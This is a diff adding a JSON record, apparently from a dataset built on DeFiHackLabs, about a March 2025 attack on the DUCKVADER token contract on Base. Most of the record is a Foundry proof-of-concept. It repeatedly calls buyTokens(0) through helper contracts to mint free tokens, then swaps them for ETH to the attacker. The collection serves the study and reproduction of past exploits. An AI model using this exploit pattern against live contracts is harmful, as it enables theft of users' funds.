@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20250301_duckvader",
+  "slug": "duckvader_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "DUCKVADER",
+  "attack_date": "2025-03-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:basescan.org/address/0xaa8f35183478b8eced5619521ac3eb3886e98c56#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : ~ 5 ETH\n// Attacker : https://basescan.org/address/0x2383a550e40a61b41a89da6b91d8a4a2452270d0\n// Attack Contract : https://basescan.org/address/0x652f9ac437a870ce273a0be9d7e7ee03043a91ff\n// Vulnerable Contract : https://basescan.org/address/0xaa8f35183478b8eced5619521ac3eb3886e98c56\n// Attack Tx : https://basescan.org/tx/0x9bb1401233bb9172ede2c3bfb924d5d406961e6c63dee1b11d5f3f79f558cae4\n\n// @Info\n// Vulnerable Contract Code : https://basescan.org/address/0xaa8f35183478b8eced5619521ac3eb3886e98c56#code\n\n// @Analysis\n// Post-mortem : N/A\n// Twitter Guy : https://x.com/TenArmorAlert/status/1899378096056201414\n// Hacking God : N/A\n\naddress constant DUCKVADER = 0xaa8f35183478B8EcEd5619521Ac3Eb3886E98c56;\naddress constant wETH = 0x4200000000000000000000000000000000000006;\naddress constant UNISWAP_ROUTER = 0x4752ba5DBc23f44D87826276BF6Fd6b1C372aD24;\n\ncontract DUCKVADER_exp is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 27_445_835 - 1;\n\n    function setUp() public {\n        vm.createSelectFork(\"base\", blocknumToForkFrom);\n        vm.label(DUCKVADER, \"DUCKVADER\");\n        vm.label(UNISWAP_ROUTER, \"Uniswap: V2 Router02\");\n    }\n\n    function testExploit() public balanceLog {\n        AttackContract attackContract = new AttackContract();\n        attackContract.attack();\n    }\n\n    receive() external payable {\n        // This contract is used to receive ETH from the attack contract\n    }\n}\n\ncontract AttackContract {\n    address attacker;\n\n    constructor() {\n        attacker = msg.sender;\n    }\n\n    function attack() external {\n        // Call multiple times to get more tokens\n        uint256 times = 10; //200;\n        for (uint256 i = 0; i < times; i++) {\n            AttackContract2 attackContract2 = new AttackContract2();\n            attackContract2.buy();\n        }\n        IDUCKVADER(DUCKVADER).buyTokens(0);\n        IDUCKVADER(DUCKVADER).approve(UNISWAP_ROUTER, type(uint256).max);\n        uint256 balance = IDUCKVADER(DUCKVADER).balanceOf(address(this));\n        // console.log(balance);\n        address[] memory path = new address[](2);\n        path[0] = address(DUCKVADER);\n        path[1] = address(wETH);\n        IRouter(payable(UNISWAP_ROUTER)).swapExactTokensForETHSupportingFeeOnTransferTokens(\n            balance, 0, path, attacker, block.timestamp + 10\n        );\n    }\n}\n\ncontract AttackContract2 {\n    function buy() external {\n        IDUCKVADER(DUCKVADER).buyTokens(0);\n        uint256 balance = IDUCKVADER(DUCKVADER).balanceOf(address(this));\n        IDUCKVADER(DUCKVADER).transfer(msg.sender, balance);\n    }\n}\n\ninterface IDUCKVADER is IERC20 {\n    function buyTokens(uint256 usdtAmount) external payable;\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2025-03/DUCKVADER_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://x.com/TenArmorAlert/status/1899378096056201414"
+    ]
+  }
+}
